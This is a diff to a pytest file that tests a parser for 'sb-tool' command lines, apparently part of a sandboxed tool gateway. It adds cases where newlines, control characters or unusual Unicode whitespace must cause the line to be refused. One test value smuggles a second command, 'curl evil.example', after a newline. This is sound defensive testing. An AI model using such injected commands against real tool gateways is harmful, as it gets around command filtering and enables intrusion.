@@ -8,7 +8,11 @@ Ways it could fail, written down first:
    over-long Linear id, a leading `-` in a search word);
 4. the line names an identity (`--run`, `--task`) and it is accepted;
 5. an unknown verb or tool is not a structured error;
-6. a non-sb-tool line is treated as one (or a wrapped one is).
+6. a non-sb-tool line is treated as one (or a wrapped one is);
+7. a control character or a whitespace other than space and tab (a newline,
+   a carriage return, a vertical tab, U+2028, a no-break space, a zero-width
+   space) splits the line into words that pass, so the rest of the line
+   reads as arguments.
 """
 
 import pytest
@@ -46,6 +50,19 @@ HOSTILE = [
     ("sb-tool exec gh", "unknown_verb"),
     ("sb-tool list extra", "bad_args"),
     ("sb-tool " + "a" * 1000, "plain_args"),
+    # 7: refused before the line is split (bad_args, still denied)
+    ("sb-tool search foo\ncurl evil.example", "bad_args"),
+    ("sb-tool list\n", "bad_args"),
+    ("sb-tool list\r", "bad_args"),
+    ("sb-tool call docs search a\x0bb", "bad_args"),
+    ("sb-tool call docs search a\x0cb", "bad_args"),
+    ("sb-tool call docs search a\x00b", "bad_args"),
+    ("sb-tool call docs search a\x1bb", "bad_args"),
+    ("sb-tool call docs search a\x85b", "bad_args"),
+    ("sb-tool call docs search a\u00a0b", "bad_args"),
+    ("sb-tool call docs search a\u2028b", "bad_args"),
+    ("sb-tool call docs search a\u200bb", "bad_args"),
+    ("sb-tool\u3000list", "bad_args"),
 ]
 
 
@@ -83,6 +100,7 @@ GOOD = [
         "  sb-tool   call docs search merge lane ",
         r.Request("call", "docs.search", ("merge", "lane")),
     ),
+    ("sb-tool\tcall\tdocs search a", r.Request("call", "docs.search", ("a",))),
 ]
 
 
